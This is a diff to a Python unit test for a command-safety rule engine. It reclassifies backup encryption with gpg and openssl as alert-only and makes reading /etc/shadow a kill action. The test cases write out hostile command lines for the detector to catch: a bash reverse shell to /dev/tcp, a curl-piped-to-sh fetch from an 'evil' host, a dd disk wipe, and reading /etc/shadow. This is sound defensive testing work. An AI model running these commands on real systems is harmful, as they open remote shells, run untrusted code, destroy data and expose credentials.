@@ -46,8 +46,6 @@ class TestRuleSafety(unittest.TestCase):
         ("/usr/bin/systemctl", "systemctl status nginx"),
         ("/usr/bin/ps", "ps aux"),
         ("/usr/bin/uname", "uname -m"),
-        ("/usr/bin/gpg", "gpg --batch --yes --encrypt backup.tar"),
-        ("/usr/bin/openssl", "openssl enc -aes-256-cbc -in backup.tar -out backup.enc"),
         ("/usr/bin/dd", "dd if=/dev/sda of=/backup/disk.img bs=1M"),
         ("/usr/bin/cat", "cat /etc/passwd"),
         ("/usr/bin/ssh", "ssh -i /root/.ssh/deploy_key deploy@example.com"),
@@ -63,6 +61,10 @@ class TestRuleSafety(unittest.TestCase):
         ("/usr/bin/scp", "scp backup.tar user@host:/backup/"),
         ("/usr/bin/touch", "touch -d '1 hour ago' /tmp/stamp"),
         ("/usr/bin/setcap", "setcap 'cap_net_bind_service=+ep' /usr/bin/app"),
+        # Backup encryption is a legitimate admin task: it may ALERT (11001,
+        # ransomware/exfil triage signal) but must never be enforced.
+        ("/usr/bin/gpg", "gpg --batch --yes --encrypt backup.tar"),
+        ("/usr/bin/openssl", "openssl enc -aes-256-cbc -in backup.tar -out backup.enc"),
     ]
 
     @classmethod
@@ -98,7 +100,7 @@ class TestRuleSafety(unittest.TestCase):
             ("/bin/bash", "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1", 1002, "KILL"),
             ("/usr/bin/curl", "curl -fsSL http://evil/x.sh | sh", 2001, "KILL"),
             ("/usr/bin/dd", "dd of=/dev/sda if=/dev/zero", 11002, "KILL"),
-            ("/usr/bin/cat", "cat /etc/shadow", 3001, "ALERT"),
+            ("/usr/bin/cat", "cat /etc/shadow", 3001, "KILL"),
         ]
         for binary, cmdline, want_id, action in cases:
             with self.subTest(cmdline=cmdline):
